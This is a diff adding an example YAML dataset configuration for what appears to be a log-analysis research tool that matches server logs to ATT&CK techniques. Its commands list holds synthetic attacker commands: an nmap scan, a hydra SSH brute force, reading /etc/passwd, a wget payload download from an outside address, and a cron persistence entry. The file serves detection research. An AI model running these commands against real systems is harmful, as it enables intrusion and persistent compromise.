@@ -1,0 +1,54 @@
+# Example dataset: a few synthetic log lines from a web server, a database server and the
+# attacker's machine. Copy this file for a new dataset. Relative paths are relative to
+# this file. Only `reference_techniques` and one way to mark attack lines are required.
+# README.md lists every key, including archives, file patterns, label files and structured
+# log formats; datasets/paper/ holds the files of the paper's datasets.
+
+name: example                     # results go to outputs/<name>/
+
+# --- Step 1: normalize ----------------------------------------------------------------
+logs: example/logs                # folder with the raw text logs; every text file below it is read
+host_level: 0                     # host = folder at this depth below `logs` (logs/<host>/...)
+year: 2024                        # year for syslog lines, which carry none
+
+# Attack lines: rows whose timestamp falls in a window, on one of its hosts (all hosts if
+# `hosts` is left out). Alternatively, or in addition, list the attack lines explicitly:
+# attack_lines: labels.csv        # CSV with columns source_file,line_no
+attack_windows:
+  - start: 2024-03-05T10:00:00Z
+    end: 2024-03-05T10:30:00Z
+    hosts: [web, attacker]
+
+# If the logs are not line-based text, write a converter that produces the normalized CSV
+# (columns host, source_file, line_no, timestamp, is_attack, message), remove `logs:`
+# and point to its output instead:
+# normalized: my_converted.csv
+
+# --- Step 2: match --------------------------------------------------------------------
+exclude_hosts: [attacker]         # rows from these hosts are ignored: a defender never sees
+                                  # the attacker's own machine. Host names here, in
+                                  # attack_windows and in commands are whole names,
+                                  # case-insensitive, with optional wildcards (web-*, *attacker*)
+exclude_text: []                  # rows containing these strings are ignored, e.g. the
+                                  # tools that collected the dataset
+decode: []                        # optional decoders: base64 (PowerShell -enc), hex (auditd)
+min_enrichment: 2                 # keep a technique if E(t) > this value
+
+# --- Step 3: query (optional) ----------------------------------------------------------
+# The commands the attacker executed, with their techniques. A command only counts as
+# observed in rows of the listed hosts (any host if left out).
+commands:
+  - {time: 2024-03-05T10:00:03Z, cmd: "nmap -sV -p- 10.0.0.5", techniques: [T1046], hosts: [web]}
+  - {time: 2024-03-05T10:02:10Z, cmd: "hydra -l admin -P rockyou.txt ssh://10.0.0.5", techniques: [T1110.001], hosts: [web]}
+  - {time: 2024-03-05T10:05:02Z, cmd: "whoami", techniques: [T1033]}
+  - {time: 2024-03-05T10:05:31Z, cmd: "uname -a", techniques: [T1082]}
+  - {time: 2024-03-05T10:06:12Z, cmd: "cat /etc/passwd", techniques: [T1087.001]}
+  - {time: 2024-03-05T10:07:45Z, cmd: "ps aux", techniques: [T1057]}
+  - {time: 2024-03-05T10:08:20Z, cmd: "wget http://198.51.100.7/x.sh -O /tmp/x.sh", techniques: [T1105]}
+  - {time: 2024-03-05T10:09:03Z, cmd: "chmod +x /tmp/x.sh", techniques: [T1222.002]}
+  - {time: 2024-03-05T10:10:14Z, cmd: "(crontab -l; echo \"*/5 * * * * /tmp/x.sh\") | crontab -", techniques: [T1053.003]}
+  - {time: 2024-03-05T10:12:40Z, cmd: "sudo -l", techniques: [T1548.003]}
+
+# --- Step 4: score ----------------------------------------------------------------------
+# The techniques the dataset documents (from its labels, attack scripts or report).
+reference_techniques: [T1046, T1110.001, T1033, T1082, T1087.001, T1057, T1105, T1222.002, T1053.003, T1548.003]
